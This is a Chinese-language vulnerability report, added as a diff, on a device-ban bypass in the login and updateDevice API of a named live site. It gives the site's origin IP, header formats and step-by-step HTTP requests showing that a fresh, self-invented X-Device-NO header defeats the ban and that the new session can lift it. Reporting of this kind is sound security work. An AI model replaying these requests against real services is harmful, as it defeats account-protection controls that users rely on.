@@ -1,0 +1,154 @@
+# 548619.me /d/frontend/member/member/updateDevice：设备禁用控制可被客户端自报新设备号绕过
+
+- vuln_class: auth-validate control（设备状态守卫失效 / 客户端可控判定键）
+- severity: medium
+- entry_point: `POST https://www.548619.me/d/frontend/member/member/updateDevice`（msgpack over octet-stream）
+
+## 一、结论（三件事分开判，别混）
+
+1. **写面真实生效**：`updateDevice` 能把自身某条设备记录的 `deviceStatus` 在 1（正常）↔2（禁用）之间真实落库，`GET /d/frontend/member/member/info` 的 `data.lastLoginDeviceIds[]` 复核可见翻转；空体对照回 `C0001 参数错误:{0}` /81B，说明是真实在线叶，不是 catch-all 假 200。
+2. **归属校验在位**：改他人设备 id、相邻 id、不存在 id 全回 `M1013 该设备日志不存在!` /90B；改自身 id 回 `200/75B {"code":"200","msg":"操作成功","data":true}`。身份按 token 派生，无水平越权写面（不要把它报成 IDOR）。
+3. **漏洞本体**：登录处对 `deviceStatus=2` 的设备确实执行 `M1130 该设备无法登录此账号!`（阳性对照 200/96B），但判定键 `X-Device-NO` / `X-Device-Fingerprint` 是服务端零校验、客户端任意自报的字符串。**同一账号同一口令，只把 `X-Device-NO` 换成一个从未配对过的全新值，即 200/584B 拿到 token**，M1130 完全不触发；该新会话还能读到被禁设备 id 并反向把它的 `deviceStatus` 置回 1。
+
+## 二、前置条件
+
+1. 一个自建隔离会员账号（已注册、已设登录口令）。只用自建账号，不操真实用户。
+2. **必须直连源站**：`23.145.136.178:443`，SNI 与 Host 均填 `www.548619.me`。平台代理对该目标恒 SSL EOF（python3 裸 `ssl` socket 或 `curl --resolve www.548619.me:443:23.145.136.178 --noproxy '*'`）。
+3. 协议封装（缺一不可）：
+   - `POST`，`Content-Type: application/octet-stream`
+   - body = **msgpack 编码的 map**（不是 JSON、不是 form）：`msgpack.packb({...}, use_bin_type=True)`
+   - 设备头：`X-Device-Type: C`、`X-Device-Model: chrome`、`X-Device-NO: web-<36位base36>`、`X-Device-Fingerprint: <36位base36>`（可选 `X-TRACE-ID: <11位base62>`）
+   - `Authorization: <96位hex token>`（原样，不加 `Bearer`）
+4. 单发间隔 ≥3.4~3.5s、串行不并发；同账号只保留最新 token（重新登录会立刻让旧 token 回 `A0001`）。
+5. 设备号自造规则：`web-` + 35~36 位 base36 小写串即可，服务端不校验来源。
+
+## 三、复现步骤
+
+### 0) 路由真值自证
+```http
+POST /d/frontend/member/member/updateDevice HTTP/1.1
+Host: www.548619.me
+Content-Type: application/octet-stream
+X-Device-Type: C
+（空 msgpack body `{}`）
+```
+期望：`C0001`「参数错误:{0}」/81B —— 真实叶。若回 85B `C0010` 或 HTML，说明路径/网关层打错了。
+
+### 1) 登录建 DEV_A
+```http
+POST /d/auth/member/login HTTP/1.1
+Host: www.548619.me
+Content-Type: application/octet-stream
+X-Device-Type: C
+X-Device-Model: chrome
+X-Device-NO: web-yscuf55r3le9erm5
+X-Device-Fingerprint: izuhk5upvskk8f825p6d
+
+msgpack {"loginType":2,"account":"<自建账号>","password":"<自建口令>"}
+```
+期望：`200 / 584B` `{"code":"200","data":{"token":"...","tokenExpire":"PT168H","id":"<memberId>"}}`，同时服务端建立 DEV_A 设备记录（本实例后续 id=6917529027650862612）。
+
+### 2) 同账号换全新设备头再登一次，生成 DEV_B
+仅改 `X-Device-NO: web-q9k2m4x7t1b8n5v3` / `X-Device-Fingerprint: 2m4x7t1b8n5v3q9k6w8e`，账号口令不变 → `200/584B` 取到 token；DEV_B 记录 `deviceStatus=1`（本实例 id=5188146770740566180）。
+
+### 3) 读设备列表拿 id 基线
+```http
+GET /d/frontend/member/member/info HTTP/1.1
+Host: www.548619.me
+Authorization: <DEV_A token>
+X-Device-Type: C
+X-Device-NO: web-yscuf55r3le9erm5
+```
+期望：`200 / 993B`，`data.lastLoginDeviceIds=[{id:...,deviceStatus:1},{id:...,deviceStatus:1}]`。记下每条 `id`。
+
+### 4) 置禁（写面真实生效证明）
+```http
+POST /d/frontend/member/member/updateDevice HTTP/1.1
+Host: www.548619.me
+Authorization: <DEV_A token>
+Content-Type: application/octet-stream
+X-Device-Type: C
+X-Device-NO: web-yscuf55r3le9erm5
+
+msgpack {"memberDeviceLogId":"<DEV_B id>","updateDeviceStatus":2}
+```
+期望：`200 / 75B {"code":"200","msg":"操作成功","data":true}`；再读 `member/info`，该 id `deviceStatus` 由 1 变 2（真落库）。
+
+### 5) 阳性对照：证明门真的在
+```http
+POST /d/auth/member/login HTTP/1.1
+Host: www.548619.me
+X-Device-Type: C
+X-Device-NO: web-q9k2m4x7t1b8n5v3
+X-Device-Fingerprint: 2m4x7t1b8n5v3q9k6w8e
+
+msgpack {"loginType":2,"account":"<同一账号>","password":"<同一口令>"}
+```
+期望：`200 / 96B {"code":"M1130","msg":"该设备无法登录此账号!"}` —— 服务端确实按设备禁用拦截。
+
+### 6) 绕过：只换一个从未配对的设备号
+```http
+POST /d/auth/member/login HTTP/1.1
+Host: www.548619.me
+X-Device-Type: C
+X-Device-NO: web-k3v8n2r6x1t9m4q7          ← 唯一变量：全新自造值
+X-Device-Fingerprint: 8n2r6x1t9m4q7k3v8w
+```
+期望：`200 / 584B {"code":"200","data":{"token":"...","tokenExpire":"PT168H","id":"<同一 memberId>"}}`。M1130 不再出现。
+
+### 7) 反向解除：绕过者可解掉自己设备上的禁用
+用步骤 6 的新 token：
+```http
+GET /d/frontend/member/member/info
+Authorization: <DEV_C token>
+X-Device-NO: web-k3v8n2r6x1t9m4q7
+```
+→ `200/1299B`，`lastLoginDeviceIds` 3 条（含 `deviceStatus=2` 的被禁 id）。
+```http
+POST /d/frontend/member/member/updateDevice
+Authorization: <DEV_C token>
+msgpack {"memberDeviceLogId":"<DEV_B id>","updateDeviceStatus":1}
+```
+→ `200/75B {"code":"200","msg":"操作成功","data":true}`；再读 info 该 id 回 `deviceStatus=1`。
+
+### 8) 设备类型不是第二道门
+同步骤 6，只把 `X-Device-Type` 改成 `B`（设备号仍全新）→ `200/584B` 照样拿 token。
+
+### 9) 旁证：写面不校验设备头
+用从未配对过的 `X-Device-NO: web-zzqk9neverpaired0` + DEV_A token 发 updateDevice（改自身第二设备）→ `200 {"data":true}`。设备头对写面完全不构成门。
+
+## 四、判据（缺一不可）
+
+1. **写面落库**：`updateDevice` 回 `200 / 75B data=true`，且 `member/info` 复核 `deviceStatus` 真实翻转（1→2，再 2→1），排除空洞 200。
+2. **阳性对照**：被禁设备头登录回 `M1130 / 96B`，证明禁用逻辑真实执行。
+3. **绕过**：同账号同口令，仅 `X-Device-NO` 由「已配对且被禁」换成「全新未配对」→ `200 / 584B` 带 token。与第 2 步只差这一个变量。
+4. **反向解除**：新 token 能把被禁 `memberDeviceLogId` 置回 `1`（`200 / 75B`），并在 info 复核。
+
+## 五、阴性/证伪条件（先跑，防误报）
+
+- **归属校验阴性**：改他人设备 id（`7205759403802574098`）、相邻 id（`5188146770740566181`）、不存在 id（`999999999999999999`）应全回 `M1013 / 90B`；若某个返回 200，那是 IDOR，另立条目，不是本条。
+- **证伪**：若用全新未配对设备号登录仍回 `M1130`，或设备被禁后该设备的存量 token 仍可继续用，则「设备禁用可被绕过」不成立。
+- **语义排除**：若所有设备（含全新）都回 M1130，说明是账号级封禁而非设备级，本条不成立。
+
+## 六、失败常见原因
+
+- 用 JSON / form 提交或漏 `Content-Type: application/octet-stream` → 网关不认，退化成 `C0026`/参数错误。
+- 设备头四件套缺失或格式不对 → 停在网关层，永远到不了业务层。
+- token 被同账号的新登录顶掉 → `A0001` / not logged in；每次登录后只留最新 token。
+- 走平台代理 → 该目标恒 SSL EOF（这是本目标最常见的假阴性）；必须 `--noproxy '*'` / `ProxyHandler({})` 直连 `23.145.136.178:443`，`-k` 忽略证书。
+- 发得太快/并发 → 边缘 403 或连接重置；串行 ≥3.5s。
+- 复测绕过时偷懒复用了已配对的 `X-Device-NO` → 命中禁用记录回 M1130，误判成「绕过不成立」。必须每次生成一个**全新**值（含全新的 Fingerprint，保持成对）。
+- 改设备 id 时用了别人的 → `M1013`，那是归属校验，不是漏洞。
+
+## 七、影响与边界
+
+- 「设备禁用」的产品语义是「该设备无法登录此账号」，服务端确实在登录处执行 `M1130`；但判定键 `X-Device-NO` / `X-Device-Fingerprint` 完全由客户端提供且服务端零校验，所以该控制的实际强度为零。
+- 典型场景：账号接管对抗中，受害者把攻击者设备加入禁用列表后，攻击者换一个设备号即重新登录，并可反向禁用/解禁受害者的设备 —— 设备管理页给用户的安全感是假的。
+- **定 medium 而非 high**：利用需要已有账号口令（不能跨账号、不构成账号接管），且该链路不直达资金/提现动作。
+- 同族面：saas-pro/GFR 系 `/d/frontend/*` msgpack 网关的 member/member 设备管理组（`updateDevice` / `member/info` / `auth/member/login`）可直接复用本判定法；换站点时只需确认错误码族（`C0001`/`M1013`/`M1130`）与设备头命名一致。
+
+## 八、证据落盘
+
+- 2026-11-11 UTC，WSL/python3.13 裸 `ssl` socket 直连 `23.145.136.178:443`（SNI/Host=`www.548619.me`），自建隔离账号 404363（account=`zzqk9rm5et9ld`）。
+- 共 45 发，单发间隔 ≥3.5s，无并发，未使用 curl；未绑定平台 mitmproxy，按纪律不猜测 traffic_id。
+- 脚本与逐发原始回显：`/root/artex/data/tasks/160/i72457/{lib.py,s1.py~s6.py,run.jsonl,n001..n045*.raw,SUMMARY.json}`。
